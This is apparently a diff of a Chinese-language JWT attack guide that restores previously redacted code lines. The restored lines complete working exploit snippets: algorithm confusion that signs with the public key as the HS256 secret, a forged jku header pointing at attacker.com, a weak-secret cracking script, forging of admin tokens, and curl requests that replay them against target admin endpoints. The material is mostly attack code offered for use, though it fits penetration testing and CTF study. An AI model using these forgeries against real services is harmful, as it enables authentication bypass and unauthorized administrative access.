@@ -87,7 +87,7 @@ payload = {
     'exp': 9999999999
 }
 # Sign with HS256 using the PUBLIC key as HMAC secret
-token = <REDACTED>, pubkey_clean, algorithm='HS256')
+token = jwt.encode(payload, pubkey_clean, algorithm='HS256')
 print(token)
 ```
 
@@ -230,7 +230,7 @@ header = {
     'jku': 'http://attacker.com:8080/jwks.json',
     'kid': 'attacker-key'
 }
-token = <REDACTED>, private_key, algorithm='RS256', headers=header)
+token = jwt.encode(payload, private_key, algorithm='RS256', headers=header)
 print(token)
 ```
 
@@ -427,7 +427,7 @@ import jwt
 import sys
 import os
 
-TOKEN = <REDACTED> if len(sys.argv) > 1 else 'YOUR_TOKEN_HERE'
+TOKEN = sys.argv[1] if len(sys.argv) > 1 else 'YOUR_TOKEN_HERE'
 
 # 常见弱密钥（优先尝试）
 WEAK_SECRETS = [
@@ -475,15 +475,15 @@ print("[-] Secret not found in all wordlists")
 ```python
 import jwt
 
-SECRET = '<REDACTED>'
+SECRET = 'cracked_secret'
 payload = {'user': 'admin', 'role': 'admin', 'is_admin': True, 'sub': '1'}
-token = <REDACTED>, SECRET, algorithm='HS256')
+token = jwt.encode(payload, SECRET, algorithm='HS256')
 print(f"Forged token: {token}")
 ```
 
 ```bash
 curl -H "Authorization: Bearer FORGED_TOKEN" http://target/api/admin
-curl -b "token=<REDACTED>" http://target/dashboard
+curl -b "token=FORGED_TOKEN" http://target/dashboard
 ```
 
 ---
@@ -510,7 +510,7 @@ for alg in algs:
 ```python
 # 尝试添加 aud
 payload = {'user': 'admin', 'aud': 'admin-api'}
-token = <REDACTED>, secret, algorithm='HS256')
+token = jwt.encode(payload, secret, algorithm='HS256')
 
 # 或尝试移除 aud 约束
 # 在 Token 中删除 aud 字段
@@ -535,7 +535,7 @@ payload = {
     'exp': int(time.time()) + 86400,  # 未来过期
     'iat': int(time.time()) - 10        # 过去签发
 }
-token = <REDACTED>, secret, algorithm='HS256')
+token = jwt.encode(payload, secret, algorithm='HS256')
 
 # 如果服务端只检查 exp 是否在当前时间之前，但不检查 iat 是否合理
 # 可尝试让 iat 在未来，exp 在更远的未来
